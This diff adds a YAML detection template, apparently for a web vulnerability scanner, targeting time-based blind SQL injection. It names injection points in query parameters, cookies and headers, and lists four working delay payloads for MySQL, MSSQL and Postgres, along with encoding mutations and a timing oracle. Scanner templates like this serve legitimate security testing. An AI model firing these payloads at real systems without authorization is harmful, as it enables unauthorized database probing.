@@ -1,0 +1,48 @@
+id: sqli-time-based-blind
+vuln_class: sqli
+title: Time-based blind SQLi confirmed by a conditional delay
+tech_signature:
+  surface:
+  - id
+  - search
+  - login
+  - token
+  - filter
+  - slug
+  backend:
+  - sql
+  - mysql
+  - mssql
+  - postgres
+  - oracle
+  - sqlite
+injection_points:
+- in: query-param
+  field: id|slug|filter|token
+- in: cookie
+  field: session|id|tracking
+- in: header
+  field: X-Forwarded-For|User-Agent
+payloads:
+- ''' AND SLEEP(5)-- -'
+- '''; WAITFOR DELAY ''0:0:5''-- -'
+- ''' AND (SELECT 1 FROM pg_sleep(5))-- -'
+- ''' OR IF(1=1,SLEEP(5),0)-- -'
+mutations:
+- url-encode
+- comment-variant
+- case-toggle
+oracle:
+  type: timing-blind
+  signal: response latency jumps by the injected delay (~5s) only when the time-conditional
+    payload is sent, and a 0s control returns promptly — repeatable across trials
+  detect:
+    delay_seconds: 5
+    baseline_fast: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: SQL Injection/README.md
